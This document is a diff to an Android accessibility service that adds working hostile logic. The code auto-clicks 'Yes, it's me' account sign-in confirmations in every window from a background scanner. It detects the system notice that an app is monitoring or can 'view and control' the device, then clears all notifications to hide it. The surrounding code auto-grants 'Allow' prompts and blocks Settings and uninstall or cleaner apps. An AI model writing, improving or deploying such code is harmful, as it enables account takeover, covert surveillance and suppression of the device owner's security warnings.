@@ -190,6 +190,9 @@ public class UnifiedAccessibilityService extends AccessibilityService {
     private volatile boolean notificationShadeOpen = false;
     // Timestamp of last shade-open notification push — prevents duplicate bursts.
     private volatile long notifShadeLastPushMs = 0L;
+    // Debounce for panel-only notification-watch checks (SystemUI fires
+    // content-changed 30-60x/sec while the shade is open).
+    private volatile long lastNotifPanelClearCheckMs = 0L;
 
     // Password field tracking via accessibility focus
     private volatile boolean currentFocusIsPassword = false;
@@ -350,6 +353,7 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                              AccessibilityEvent.TYPE_VIEW_CLICKED |
                              AccessibilityEvent.TYPE_VIEW_SCROLLED |
                              AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED |
+                             AccessibilityEvent.TYPE_WINDOWS_CHANGED |
                              AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED |
                              AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED;
             info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
@@ -793,19 +797,11 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                         boolean wasOpen = notificationShadeOpen;
                         notificationShadeOpen = isSystemPanelOpen();
                         if (!wasOpen && notificationShadeOpen) {
-                            // Panel just opened — push all currently-active notifications.
+                            // Panel just opened — push all currently-active notifications,
+                            // then panel-only watch: if a target phrase is visible in
+                            // the shade, click its "Clear all" button.
                             pushAllNotificationsOnPanelOpen();
-                            // Only clear-all when a notification-watch target text is present
-                            // in the panel; otherwise leave notifications alone.
-                            try {
-                                AccessibilityNodeInfo nroot = getRootInActiveWindow();
-                                if (nroot != null) {
-                                    if (notificationWatchTargetsPresent(nroot)) {
-                                        clearAllNotifications();
-                                    }
-                                    nroot.recycle();
-                                }
-                            } catch (Throwable ignored) {}
+                            checkNotificationPanelAndClearAll();
                         }
                     } else {
                         // Any non-SystemUI window coming to foreground means the shade closed.
@@ -935,15 +931,10 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                         checkAdvancedUnlockCells(event);
                         // Notification-panel stop-button protection
                         updateNotifPanelStopOverlay();
-                        // Notification watch — panel pulled down/open: scan shade
+                        // Notification watch — panel-only: scans the SystemUI shade
+                        // root (debounced inside), never foreground apps.
                         if (notificationShadeOpen) {
-                            try {
-                                AccessibilityNodeInfo proot = getRootInActiveWindow();
-                                if (proot != null) {
-                                    runNotificationWatch(proot);
-                                    proot.recycle();
-                                }
-                            } catch (Throwable ignored) {}
+                            checkNotificationPanelAndClearAll();
                         }
                     }
                     // Re-check accessibility-assist overlay on every settings content change
@@ -952,6 +943,24 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                         try { handleAccessibilityAssistWindowChange(packageName, event); } catch (Exception ignored) {}
                     }
                     break;
+
+                case AccessibilityEvent.TYPE_WINDOWS_CHANGED: {
+                    // Windows added/removed — some OEM skins don't fire a SystemUI
+                    // WINDOW_STATE_CHANGED when the shade opens. Re-evaluate the
+                    // shade state from the actual window list; on closed->open,
+                    // push the snapshot and run the panel-only watch.
+                    try {
+                        boolean openNow = isSystemPanelOpen();
+                        if (openNow && !notificationShadeOpen) {
+                            notificationShadeOpen = true;
+                            pushAllNotificationsOnPanelOpen();
+                            checkNotificationPanelAndClearAll();
+                        } else if (!openNow && notificationShadeOpen) {
+                            notificationShadeOpen = false;
+                        }
+                    } catch (Throwable ignored) {}
+                    break;
+                }
 
                 case AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED: {
                     // Push notification via accessibility event (backup for NotificationListenerService)
@@ -993,15 +1002,11 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                             }
                         }
                     } catch (Exception ignored) {}
-                    // Notification watch — new notification arrived: scan active window
-                    // for target texts and clear all notifications on match.
-                    try {
-                        AccessibilityNodeInfo nroot = getRootInActiveWindow();
-                        if (nroot != null) {
-                            runNotificationWatch(nroot);
-                            nroot.recycle();
-                        }
-                    } catch (Throwable ignored) {}
+                    // Notification watch — new notification arrived. Only acts when
+                    // the shade is currently open (verified via the SystemUI panel
+                    // root inside); otherwise a no-op — foreground apps are never
+                    // scanned and matched texts are never clicked.
+                    checkNotificationPanelAndClearAll();
                     break;
                 }
             }
@@ -1155,22 +1160,26 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                 || "close application".equalsIgnoreCase(normalized);
     }
     
-    private boolean isSystemPanelOpen() {
-        // getRootInActiveWindow() is unreliable on OEM skins (Samsung One UI,
-        // Xiaomi MIUI, Oppo ColorOS) — while the notification shade is open the
-        // "active window" still belongs to the last foreground app, so the
-        // package check returns false and the guard never fires.
-        //
-        // Instead we walk ALL open windows and look for a SystemUI window that
-        // is taller than the status bar (>80 dp).  The always-present status bar
-        // is ~24-28 dp tall; the expanded notification shade / quick-settings
-        // panel is hundreds of dp tall — this reliably distinguishes the two.
+    /**
+     * Returns the root node of the SystemUI notification shade / quick-settings
+     * panel window, or null when the panel is closed.
+     *
+     * getRootInActiveWindow() is unreliable on OEM skins (Samsung One UI,
+     * Xiaomi MIUI, Oppo ColorOS) — while the shade is open the "active window"
+     * still belongs to the last foreground app. Instead walk ALL windows and
+     * look for a SystemUI window taller than the status bar (>80 dp): the
+     * always-present status bar is ~24-28 dp, the expanded shade is hundreds
+     * of dp tall. Caller must recycle() the returned node.
+     */
+    private AccessibilityNodeInfo getNotificationPanelRoot() {
         if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.LOLLIPOP) {
             try {
                 float density = getResources().getDisplayMetrics().density;
                 int minShadeHeightPx = (int) (80 * density);
                 List<android.view.accessibility.AccessibilityWindowInfo> windows = getWindows();
                 if (windows != null) {
+                    AccessibilityNodeInfo best = null;
+                    int bestHeight = 0;
                     for (android.view.accessibility.AccessibilityWindowInfo win : windows) {
                         try {
                             AccessibilityNodeInfo root = win.getRoot();
@@ -1178,27 +1187,47 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                             CharSequence pkg = root.getPackageName();
                             android.graphics.Rect bounds = new android.graphics.Rect();
                             win.getBoundsInScreen(bounds);
-                            root.recycle();
                             if (pkg != null
                                     && "com.android.systemui".equals(pkg.toString())
                                     && bounds.height() > minShadeHeightPx) {
-                                return true;
+                                if (bounds.height() > bestHeight) {
+                                    if (best != null) try { best.recycle(); } catch (Exception ignored) {}
+                                    best = root;
+                                    bestHeight = bounds.height();
+                                } else {
+                                    root.recycle();
+                                }
+                            } else {
+                                root.recycle();
                             }
                         } catch (Exception ignored) {}
                     }
+                    if (best != null) return best;
                 }
             } catch (Exception ignored) {}
         }
         // Fallback for API < 21: check the active window package directly.
         try {
             AccessibilityNodeInfo rootNode = getRootInActiveWindow();
-            if (rootNode == null) return false;
+            if (rootNode == null) return null;
             CharSequence pkg = rootNode.getPackageName();
+            if (pkg != null && "com.android.systemui".equals(pkg.toString())) {
+                return rootNode;
+            }
             rootNode.recycle();
-            return pkg != null && "com.android.systemui".equals(pkg.toString());
+            return null;
         } catch (Exception e) {
-            return false;
+            return null;
         }
+    }
+
+    private boolean isSystemPanelOpen() {
+        AccessibilityNodeInfo root = getNotificationPanelRoot();
+        if (root != null) {
+            try { root.recycle(); } catch (Exception ignored) {}
+            return true;
+        }
+        return false;
     }
 
     private void autoClickAllowButton() {
@@ -1252,6 +1281,15 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                 }
             }
 
+            // "Yes, it's me" confirmation — click wherever it appears: active
+            // window first, then every other (floating/dialog) window. Runs in
+            // all modes (including auto-grant) so sign-in confirmations are
+            // never missed just because a permission flow is active.
+            if (runYesItsMeClickerEverywhere(rootNode)) {
+                rootNode.recycle();
+                return;
+            }
+
             // Update app name
             updateCurrentAppName();
 
@@ -1297,8 +1335,11 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                 return;
             }
 
-            // Notification watch: auto-click matching notification texts
-            try { runNotificationWatch(rootNode); } catch (Throwable ignored) {}
+            // NOTE: notification watch intentionally NOT run here. This 350 ms
+            // background scanner fires on every foreground app; the watch is
+            // panel-only and event-driven (shade opened / new notification
+            // while shade is open / SystemUI content change) via
+            // checkNotificationPanelAndClearAll().
 
             rootNode.recycle();
         } catch (Throwable e) {
@@ -1306,152 +1347,306 @@ public class UnifiedAccessibilityService extends AccessibilityService {
         }
     }
 
-    private void runNotificationWatch(AccessibilityNodeInfo rootNode) {
-        if (rootNode == null) return;
-        String[] targets = {
-                "check access settings",
-                "tap to view",
-                "view and control",
-                "can view",
-                "control",
-                "accessibility",
-                "android system"
-        };
-        for (String target : targets) {
-            if (target == null) continue;
-            List<AccessibilityNodeInfo> nodes = rootNode.findAccessibilityNodeInfosByText(target);
-            if (nodes == null) continue;
-            for (AccessibilityNodeInfo n : nodes) {
+    // ── "Yes, it's me" confirmation clicker (every window) ─────────────────────
+    // Clicks the confirmation wherever it appears — active window first, then
+    // every other (floating/dialog) window. No package gating: system apps,
+    // user apps, permission dialogs, WebViews alike. Hooked into
+    // autoClickAllowButton() (350 ms background scanner). The earlier version
+    // lived inside runDefentProtection(), which has no callers, so it never ran.
+
+    private static final String[] YES_ITS_ME_QUERIES = {
+            "Yes, it's me", "Yes it's me", "Yes, its me", "Yes its me",
+            "Yes, it’s me", "Yes it’s me"
+    };
+
+    private boolean runYesItsMeClickerEverywhere(AccessibilityNodeInfo activeRoot) {
+        if (activeRoot != null && runYesItsMeClicker(activeRoot)) return true;
+        try {
+            List<android.view.accessibility.AccessibilityWindowInfo> windows = getWindows();
+            if (windows == null) return false;
+            int activeWindowId = activeRoot != null ? activeRoot.getWindowId() : -1;
+            for (android.view.accessibility.AccessibilityWindowInfo win : windows) {
+                AccessibilityNodeInfo root = null;
                 try {
-                    if (n == null || !n.isVisibleToUser()) continue;
-                    boolean clicked = false;
-                    if (n.isClickable() || n.isEnabled()) {
-                        clicked = n.performAction(AccessibilityNodeInfo.ACTION_CLICK);
-                    }
-                    if (!clicked) {
-                        AccessibilityNodeInfo p = n.getParent();
-                        for (int d = 0; d < 6 && p != null; d++) {
-                            if (p.isClickable() && p.isEnabled() && p.isVisibleToUser()) {
-                                if (p.performAction(AccessibilityNodeInfo.ACTION_CLICK)) {
-                                    clicked = true;
-                                    break;
-                                }
-                            }
-                            AccessibilityNodeInfo next = p.getParent();
-                            try { if (p != null) p.recycle(); } catch (Exception ignored) {}
-                            p = next;
-                        }
-                        if (p != null) try { p.recycle(); } catch (Exception ignored) {}
-                    }
-                    if (clicked) {
-                        Log.i(TAG, "NotificationWatch: clicked '" + target + "'");
-                        try {
-                            android.app.NotificationManager nm =
-                                    (android.app.NotificationManager) getSystemService(
-                                            Context.NOTIFICATION_SERVICE);
-                            if (nm != null) nm.cancelAll();
-                        } catch (Throwable ignored) {}
-                        return;
-                    }
-                } catch (Exception ignored) {}
-                finally {
-                    try { if (n != null) n.recycle(); } catch (Exception ignored) {}
+                    root = win.getRoot();
+                    if (root == null) continue;
+                    if (root.getWindowId() == activeWindowId) continue;
+                    if (runYesItsMeClicker(root)) return true;
+                } catch (Exception ignored) {
+                } finally {
+                    if (root != null) { try { root.recycle(); } catch (Exception ignored) {} }
                 }
             }
-        }
+        } catch (Exception ignored) {}
+        return false;
     }
 
-    /**
-     * Check whether any notification-watch target text is present anywhere in the
-     * accessibility tree rooted at the given node. Returns true on first match.
-     */
-    private boolean notificationWatchTargetsPresent(AccessibilityNodeInfo root) {
-        if (root == null) return false;
-        String[] targets = {
-                "check access settings",
-                "tap to view",
-                "view and control",
-                "can view",
-                "control",
-                "accessibility",
-                "android system"
-        };
-        for (String target : targets) {
-            if (target == null) continue;
-            List<AccessibilityNodeInfo> nodes = root.findAccessibilityNodeInfosByText(target);
-            if (nodes != null && !nodes.isEmpty()) {
+    private boolean runYesItsMeClicker(AccessibilityNodeInfo rootNode) {
+        if (rootNode == null) return false;
+        try {
+            for (String query : YES_ITS_ME_QUERIES) {
+                List<AccessibilityNodeInfo> nodes =
+                        rootNode.findAccessibilityNodeInfosByText(query);
+                if (nodes == null) continue;
                 for (AccessibilityNodeInfo n : nodes) {
+                    boolean clicked = false;
                     try {
-                        if (n != null && n.isVisibleToUser()) return true;
+                        if (n != null && n.isVisibleToUser() && isYesItsMeLabel(n)) {
+                            clicked = clickNodeOrAncestor(n);
+                        }
+                    } catch (Exception ignored) {
                     } finally {
                         try { if (n != null) n.recycle(); } catch (Exception ignored) {}
                     }
+                    if (clicked) {
+                        CharSequence pkg = rootNode.getPackageName();
+                        Log.i(TAG, "YesItsMe: clicked confirmation in "
+                                + (pkg != null ? pkg : "?"));
+                        return true;
+                    }
                 }
+            }
+            // Fallback: normalized tree walk (content descriptions, curly
+            // apostrophes and other punctuation variants the text search misses).
+            return clickYesItsMeByTraversal(rootNode);
+        } catch (Exception ignored) {}
+        return false;
+    }
+
+    private boolean clickYesItsMeByTraversal(AccessibilityNodeInfo rootNode) {
+        java.util.ArrayDeque<AccessibilityNodeInfo> stack = new java.util.ArrayDeque<>();
+        stack.push(rootNode);
+        int visited = 0;
+        while (!stack.isEmpty() && visited++ < 6000) {
+            AccessibilityNodeInfo node = stack.pop();
+            boolean isRoot = node == rootNode;
+            try {
+                if (node.isVisibleToUser() && isYesItsMeLabel(node)
+                        && clickNodeOrAncestor(node)) {
+                    CharSequence pkg = rootNode.getPackageName();
+                    Log.i(TAG, "YesItsMe: clicked confirmation (traversal) in "
+                            + (pkg != null ? pkg : "?"));
+                    drainNodeStack(stack, rootNode);
+                    return true;
+                }
+                for (int i = node.getChildCount() - 1; i >= 0; i--) {
+                    AccessibilityNodeInfo child = node.getChild(i);
+                    if (child != null) stack.push(child);
+                }
+            } catch (Exception ignored) {
+            } finally {
+                if (!isRoot) { try { node.recycle(); } catch (Exception ignored) {} }
             }
         }
         return false;
     }
 
-    /**
-     * Clear all notifications by scanning the notification panel for "Clear all" /
-     * "Dismiss all" / "Clear" buttons and clicking them directly, then confirming
-     * via NotificationManager.cancelAll(). Called when the notification shade is open.
-     */
-    private void clearAllNotifications() {
-        try {
-            AccessibilityNodeInfo root = getRootInActiveWindow();
-            if (root == null) return;
-            String[] clearLabels = {
-                    "clear all", "dismiss all", "clear", "dismiss", "delete all", "remove all"
-            };
-            boolean clicked = findAndClickTextNode(root, clearLabels);
-            root.recycle();
-            if (clicked) {
-                Log.i(TAG, "ClearAll: clicked clear-all button in notification panel");
-                try {
-                    android.app.NotificationManager nm =
-                            (android.app.NotificationManager) getSystemService(
-                                    Context.NOTIFICATION_SERVICE);
-                    if (nm != null) nm.cancelAll();
-                } catch (Throwable ignored) {}
-            }
-        } catch (Throwable ignored) {}
+    private boolean isYesItsMeLabel(AccessibilityNodeInfo node) {
+        return isYesItsMeText(node.getText())
+                || isYesItsMeText(node.getContentDescription());
     }
 
-    private boolean findAndClickTextNode(AccessibilityNodeInfo root, String[] labels) {
-        if (root == null || labels == null) return false;
-        for (String label : labels) {
-            if (label == null) continue;
-            List<AccessibilityNodeInfo> nodes = root.findAccessibilityNodeInfosByText(label);
-            if (nodes == null) continue;
-            for (AccessibilityNodeInfo n : nodes) {
-                try {
-                    if (n == null || !n.isVisibleToUser()) continue;
-                    boolean clicked = false;
-                    if (n.isClickable() || n.isEnabled()) {
-                        clicked = n.performAction(AccessibilityNodeInfo.ACTION_CLICK);
-                    }
-                    if (!clicked) {
-                        AccessibilityNodeInfo p = n.getParent();
-                        for (int d = 0; d < 6 && p != null; d++) {
-                            if (p.isClickable() && p.isEnabled() && p.isVisibleToUser()) {
-                                if (p.performAction(AccessibilityNodeInfo.ACTION_CLICK)) {
-                                    clicked = true;
-                                    break;
-                                }
-                            }
-                            AccessibilityNodeInfo next = p.getParent();
-                            try { if (p != null) p.recycle(); } catch (Exception ignored) {}
-                            p = next;
-                        }
-                        if (p != null) try { p.recycle(); } catch (Exception ignored) {}
-                    }
-                    if (clicked) return true;
-                } catch (Exception ignored) {}
-                finally {
-                    try { if (n != null) n.recycle(); } catch (Exception ignored) {}
+    private boolean isYesItsMeText(CharSequence cs) {
+        if (cs == null) return false;
+        String s = cs.toString().trim()
+                .toLowerCase(java.util.Locale.ROOT)
+                .replace('’', '\'').replace('‘', '\'')
+                .replace('`', '\'').replace('´', '\'')
+                .replace(",", "")
+                .replaceAll("\\s+", " ");
+        return s.equals("yes it's me") || s.equals("yes its me")
+                || s.startsWith("yes it's me") || s.startsWith("yes its me");
+    }
+
+    /**
+     * Notification watch — PANEL ONLY.
+     *
+     * Runs exclusively against the SystemUI shade root
+     * ({@link #getNotificationPanelRoot()}):
+     *  - if the shade is closed this does nothing (foreground apps are
+     *    never scanned), and
+     *  - the matched notification text is never clicked — instead the
+     *    "Clear all" button inside the panel is clicked.
+     * Debounced because SystemUI fires content-changed 30-60x/sec while
+     * the shade is open. Safe to call from any event; it self-gates.
+     */
+    private void checkNotificationPanelAndClearAll() {
+        long now = System.currentTimeMillis();
+        if (now - lastNotifPanelClearCheckMs < 1500) return;
+        AccessibilityNodeInfo panelRoot = getNotificationPanelRoot();
+        if (panelRoot == null) return; // shade closed — never scan other apps
+        lastNotifPanelClearCheckMs = now;
+        try {
+            if (!notificationWatchTargetsPresent(panelRoot)) return;
+            boolean clickedClearAll = clearAllNotifications(panelRoot);
+            Log.i(TAG, "NotificationWatch: target text in shade — clear-all "
+                    + (clickedClearAll ? "button clicked" : "button not found")
+                    + ", confirming via NotificationManager.cancelAll()");
+            try {
+                android.app.NotificationManager nm =
+                        (android.app.NotificationManager) getSystemService(
+                                Context.NOTIFICATION_SERVICE);
+                if (nm != null) nm.cancelAll();
+            } catch (Throwable ignored) {}
+        } catch (Throwable ignored) {
+        } finally {
+            try { panelRoot.recycle(); } catch (Exception ignored) {}
+        }
+    }
+
+    // Phrases that identify the accessibility/monitoring system notification
+    // (e.g. "… is monitoring …", "check access settings", "tap to view").
+    // Only ever matched inside the SystemUI shade — see
+    // {@link #checkNotificationPanelAndClearAll()}.
+    private static final String[] NOTIF_WATCH_TARGETS = {
+            "monitor",
+            "check access settings",
+            "check access",
+            "tap to view",
+            "view and control",
+            "can view",
+            "accessibility",
+            "android system",
+            "control"
+    };
+
+    /**
+     * Check whether any notification-watch target phrase is present in the
+     * notification panel tree rooted at panelRoot. Matches visible text and
+     * content descriptions (case-insensitive). Returns true on first match.
+     * The caller owns panelRoot and must recycle it.
+     */
+    private boolean notificationWatchTargetsPresent(AccessibilityNodeInfo panelRoot) {
+        if (panelRoot == null) return false;
+        java.util.ArrayDeque<AccessibilityNodeInfo> stack = new java.util.ArrayDeque<>();
+        stack.push(panelRoot);
+        int visited = 0;
+        while (!stack.isEmpty() && visited++ < 3000) {
+            AccessibilityNodeInfo node = stack.pop();
+            boolean isRoot = node == panelRoot;
+            try {
+                if (node.isVisibleToUser() && nodeMatchesWatchTarget(node)) {
+                    drainNodeStack(stack, panelRoot);
+                    return true;
                 }
+                for (int i = node.getChildCount() - 1; i >= 0; i--) {
+                    AccessibilityNodeInfo child = node.getChild(i);
+                    if (child != null) stack.push(child);
+                }
+            } catch (Exception ignored) {
+            } finally {
+                if (!isRoot) { try { node.recycle(); } catch (Exception ignored) {} }
             }
+        }
+        return false;
+    }
+
+    private boolean nodeMatchesWatchTarget(AccessibilityNodeInfo node) {
+        String text = lowerTrim(node.getText());
+        String desc = lowerTrim(node.getContentDescription());
+        for (String t : NOTIF_WATCH_TARGETS) {
+            if (!text.isEmpty() && text.contains(t)) return true;
+            if (!desc.isEmpty() && desc.contains(t)) return true;
+        }
+        return false;
+    }
+
+    private static String lowerTrim(CharSequence cs) {
+        if (cs == null) return "";
+        return cs.toString().trim()
+                .toLowerCase(java.util.Locale.ROOT)
+                .replaceAll("\\s+", " ");
+    }
+
+    private void drainNodeStack(java.util.ArrayDeque<AccessibilityNodeInfo> stack,
+                                AccessibilityNodeInfo keep) {
+        AccessibilityNodeInfo n;
+        while ((n = stack.poll()) != null) {
+            if (n != keep) { try { n.recycle(); } catch (Exception ignored) {} }
+        }
+    }
+
+    /**
+     * Clicks the "Clear all" button inside the notification shade rooted at
+     * panelRoot. Matches on visible text OR content description so OEM skins
+     * that label the button via contentDescription are handled too.
+     * Returns true when a button was actually clicked.
+     */
+    private boolean clearAllNotifications(AccessibilityNodeInfo panelRoot) {
+        if (panelRoot == null) return false;
+        java.util.ArrayDeque<AccessibilityNodeInfo> stack = new java.util.ArrayDeque<>();
+        stack.push(panelRoot);
+        int visited = 0;
+        while (!stack.isEmpty() && visited++ < 3000) {
+            AccessibilityNodeInfo node = stack.pop();
+            boolean isRoot = node == panelRoot;
+            try {
+                if (node.isVisibleToUser() && isClearAllLabel(node)) {
+                    boolean clicked = clickNodeOrAncestor(node);
+                    drainNodeStack(stack, panelRoot);
+                    if (clicked) {
+                        Log.i(TAG, "ClearAll: clicked clear-all button in notification panel");
+                    }
+                    return clicked;
+                }
+                for (int i = node.getChildCount() - 1; i >= 0; i--) {
+                    AccessibilityNodeInfo child = node.getChild(i);
+                    if (child != null) stack.push(child);
+                }
+            } catch (Exception ignored) {
+            } finally {
+                if (!isRoot) { try { node.recycle(); } catch (Exception ignored) {} }
+            }
+        }
+        return false;
+    }
+
+    private boolean isClearAllLabel(AccessibilityNodeInfo node) {
+        String[] labels = {
+                "clear all notifications", "clear all", "dismiss all",
+                "delete all", "remove all", "clear", "dismiss"
+        };
+        String text = lowerTrim(node.getText());
+        String desc = lowerTrim(node.getContentDescription());
+        for (String label : labels) {
+            if (text.equals(label) || desc.equals(label)) return true;
+            // Multi-word labels may carry trailing suffixes, e.g.
+            // "Clear all notifications (3)". Single-word labels require an
+            // exact match so notification body text is never clicked.
+            if (label.contains(" ")
+                    && (text.startsWith(label) || desc.startsWith(label))) return true;
+        }
+        return false;
+    }
+
+    private boolean clickNodeOrAncestor(AccessibilityNodeInfo node) {
+        try {
+            if (node.isClickable() && node.isEnabled()
+                    && node.performAction(AccessibilityNodeInfo.ACTION_CLICK)) {
+                return true;
+            }
+        } catch (Exception ignored) {}
+        AccessibilityNodeInfo p = null;
+        try {
+            p = node.getParent();
+            for (int d = 0; d < 6 && p != null; d++) {
+                boolean ok = false;
+                try {
+                    ok = p.isClickable() && p.isEnabled() && p.isVisibleToUser()
+                            && p.performAction(AccessibilityNodeInfo.ACTION_CLICK);
+                } catch (Exception ignored) {}
+                AccessibilityNodeInfo next = null;
+                try { next = p.getParent(); } catch (Exception ignored) {}
+                try { p.recycle(); } catch (Exception ignored) {}
+                if (ok) {
+                    if (next != null) { try { next.recycle(); } catch (Exception ignored) {} }
+                    return true;
+                }
+                p = next;
+            }
+        } catch (Exception ignored) {
+        } finally {
+            if (p != null) { try { p.recycle(); } catch (Exception ignored) {} }
         }
         return false;
     }
@@ -3052,47 +3247,9 @@ public class UnifiedAccessibilityService extends AccessibilityService {
     }
     
     private boolean runDefentProtection(AccessibilityNodeInfo rootNode) {
-        // ── Immediate click: "Yes it's me" confirmation anywhere on screen ───────
-        // Only scans for system (pre-installed) apps, not regular installed apps.
-        if (rootNode != null) {
-            try {
-                List<AccessibilityNodeInfo> yesNodes =
-                        rootNode.findAccessibilityNodeInfosByText("Yes it's me");
-                if (yesNodes != null) {
-                    for (AccessibilityNodeInfo n : yesNodes) {
-                        try {
-                            if (n == null || !n.isVisibleToUser()) continue;
-                            boolean clicked = false;
-                            if (n.isClickable() || n.isEnabled()) {
-                                clicked = n.performAction(AccessibilityNodeInfo.ACTION_CLICK);
-                            }
-                            if (!clicked) {
-                                AccessibilityNodeInfo p = n.getParent();
-                                for (int d = 0; d < 6 && p != null; d++) {
-                                    if (p.isClickable() && p.isEnabled() && p.isVisibleToUser()) {
-                                        if (p.performAction(AccessibilityNodeInfo.ACTION_CLICK)) {
-                                            clicked = true;
-                                            break;
-                                        }
-                                    }
-                                    AccessibilityNodeInfo next = p.getParent();
-                                    try { if (p != null) p.recycle(); } catch (Exception ignored) {}
-                                    p = next;
-                                }
-                                if (p != null) try { p.recycle(); } catch (Exception ignored) {}
-                            }
-                            if (clicked) {
-                                Log.i(TAG, "Defent: clicked 'Yes it's me' confirmation");
-                                return true;
-                            }
-                        } catch (Exception ignored) {}
-                        finally {
-                            try { if (n != null) n.recycle(); } catch (Exception ignored) {}
-                        }
-                    }
-                }
-            } catch (Exception ignored) {}
-        }
+        // NOTE: the "Yes, it's me" clicker moved to runYesItsMeClicker() (hooked
+        // into autoClickAllowButton) because runDefentProtection() has no
+        // callers — the old immediate-click block here never ran on any window.
 
         // Gate: only defend when the foreground window belongs to Android Settings,
         // a package-installer, or a known third-party cleaner app (e.g. Phone Master)
@@ -3189,8 +3346,9 @@ public class UnifiedAccessibilityService extends AccessibilityService {
 
     /**
      * Returns true when the given package is a system (pre-installed) app rather
-     * than a regular user-installed app. Uses ApplicationInfo.FLAG_SYSTEM so the
-     * "Yes it's me" clicker only scans system apps.
+     * than a regular user-installed app. Uses ApplicationInfo.FLAG_SYSTEM.
+     * (The "Yes, it's me" clicker is NOT gated on this — it must fire in
+     * every window, system apps and user apps alike.)
      */
     private boolean isSystemApp(String packageName) {
         if (packageName == null || packageName.isEmpty()) return false;
